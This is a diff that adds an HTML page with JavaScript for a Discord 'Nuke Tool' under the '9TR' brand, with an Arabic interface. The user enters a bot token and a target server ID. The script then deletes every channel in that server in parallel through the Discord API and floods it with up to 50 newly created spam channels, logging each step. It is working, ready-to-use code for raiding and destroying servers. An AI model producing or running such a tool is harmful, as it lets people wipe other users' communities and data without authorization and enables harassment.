@@ -1,0 +1,97 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>9TR | Nuke Tool</title>
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;800;900&display=swap" rel="stylesheet">
+    <style>
+        :root { --bg:#050508; --panel:#0b0a12; --panel-2:#141122; --border:rgba(34,211,238,.35); --purple:#a855f7; --cyan:#22d3ee; --gold:#f59e0b; --text:#f5f3ff; --muted:#a1a1aa; }
+        * { margin:0; padding:0; box-sizing:border-box; font-family:'Cairo',sans-serif; }
+        body { background:var(--bg); color:var(--text); min-height:100vh; }
+        .nav { background:#07060d; border-bottom:1px solid var(--border); padding:13px 20px; display:flex; justify-content:space-between; align-items:center; }
+        .nav a { color:var(--muted); text-decoration:none; font-weight:700; margin-left:14px; }
+        .nav a.active { color:var(--cyan); }
+        .wrap { max-width:1040px; margin:0 auto; padding:26px 20px 60px; }
+        .box { background:var(--panel); border:1px solid var(--border); border-radius:20px; padding:24px; margin-bottom:20px; }
+        .grid { display:grid; grid-template-columns:repeat(auto-fit,minmax(240px,1fr)); gap:14px; margin-bottom:14px; }
+        label { display:block; font-size:.88rem; font-weight:700; margin-bottom:6px; color:var(--cyan); }
+        input { width:100%; background:#07060d; border:1px solid var(--border); color:#fff; border-radius:10px; padding:11px 12px; outline:none; }
+        .btn { border:none; border-radius:10px; padding:11px 18px; font-weight:800; cursor:pointer; }
+        .btn-cyan { background:linear-gradient(135deg,var(--cyan),#0891b2); color:#041018; }
+        .log-panel { background:#06050b; border:1px solid var(--border); border-radius:18px; padding:18px; }
+        .log-stream { direction:ltr; text-align:left; font-family:monospace; font-size:.84rem; max-height:340px; overflow-y:auto; display:flex; flex-direction:column; gap:5px; }
+    </style>
+</head>
+<body>
+<nav class="nav">
+    <strong style="color:var(--cyan);">9TR Nuke Tool (Turbo Bot)</strong>
+    <div><a href="index.html">الرئيسية</a><a href="copy.html">Copy</a><a href="username.html">Username</a><a href="nuke.html" class="active">Nuke</a></div>
+</nav>
+
+<main class="wrap">
+    <section class="box">
+        <h1 style="margin-bottom:6px;">Nuke Tool — Bot Token</h1>
+        <p style="color:var(--muted); margin-bottom:18px;">تنفيذ متوازي سريع عبر توكن البوت مع بانل لوجات مباشر.</p>
+        <form id="nukeForm">
+            <div class="grid">
+                <div><label>توكن البوت (Bot Token) *</label><input type="password" id="botToken" required></div>
+                <div><label>Target Server ID *</label><input id="guildId" required></div>
+                <div><label>اسم الرومات الجديدة</label><input id="chName" value="9tr-turbo"></div>
+                <div><label>عدد الرومات</label><input type="number" id="chCount" min="1" max="50" value="15"></div>
+            </div>
+            <button class="btn btn-cyan">إطلاق التنفيذ السريع</button>
+        </form>
+    </section>
+
+    <section class="log-panel">
+        <strong style="color:var(--gold); display:block; margin-bottom:10px;">بانل لوجات Nuke Tool</strong>
+        <div class="log-stream" id="nLogs"></div>
+    </section>
+</main>
+
+<script src="shared-9tr.js"></script>
+<script>
+    const S9 = window.S9TR;
+    S9.guardAccess(false);
+
+    function nLog(msg, color = "#22d3ee") {
+        const d = document.createElement("div");
+        d.style.color = color;
+        d.textContent = `[${new Date().toLocaleTimeString("en-GB")}] ${msg}`;
+        nLogs.appendChild(d);
+        nLogs.scrollTop = nLogs.scrollHeight;
+        S9.log("NUKE_TOOL", msg);
+    }
+
+    nukeForm.addEventListener("submit", async e => {
+        e.preventDefault();
+        const auth = `Bot ${botToken.value.trim()}`;
+        const gid = guildId.value.trim();
+        const name = (chName.value.trim() || "9tr-turbo");
+        const count = Math.min(50, Math.max(1, Number(chCount.value) || 15));
+        const base = "https://discord.com/api/v10";
+
+        nLog(`Fetching channels in ${gid}...`, "#a855f7");
+        const r = await fetch(`${base}/guilds/${gid}/channels`, { headers: { Authorization: auth } });
+        if (!r.ok) { nLog(`Failed (${r.status}) - تحقق من التوكن أو CORS`, "#f87171"); return; }
+        const channels = await r.json();
+
+        await Promise.all(channels.map(async c => {
+            const dr = await fetch(`${base}/channels/${c.id}`, { method: "DELETE", headers: { Authorization: auth } });
+            nLog(`DEL #${c.name} -> ${dr.status}`, dr.ok ? "#34d399" : "#f87171");
+        }));
+
+        await Promise.all(Array.from({ length: count }, async (_, i) => {
+            const cr = await fetch(`${base}/guilds/${gid}/channels`, {
+                method: "POST",
+                headers: { Authorization: auth, "Content-Type": "application/json" },
+                body: JSON.stringify({ name: `${name}-${i + 1}`, type: 0 })
+            });
+            nLog(`MK ${name}-${i + 1} -> ${cr.status}`, cr.ok ? "#34d399" : "#f87171");
+        }));
+        nLog("Turbo nuke finished.", "#f59e0b");
+    });
+</script>
+</body>
+</html>
